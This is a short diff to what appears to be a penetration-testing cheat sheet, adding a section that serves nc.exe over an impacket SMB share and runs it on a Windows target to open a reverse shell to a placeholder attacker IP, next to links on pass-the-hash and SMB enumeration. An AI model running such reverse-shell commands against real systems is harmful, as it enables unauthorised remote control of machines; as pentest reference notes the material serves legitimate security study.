@@ -12,5 +12,13 @@
 
 https://github.com/byt3bl33d3r/CrackMapExec/wiki/Using-Credentials,-NULL-Sessions,-PtH-Attacks
 
+### Download payload and trigger the reverse shell
+```
+python /some/path/impacket/examples/smbserver.py theDir .
+
+// on windows target or RCE
+copy \\<attackIP>\theDir\nc.exe C:\nc.exe;C:\nc.exe <attackIP> <PORT> -e cmd.exe
+```
+
 ### Alternative
 https://github.com/CiscoCXSecurity/enum4linux
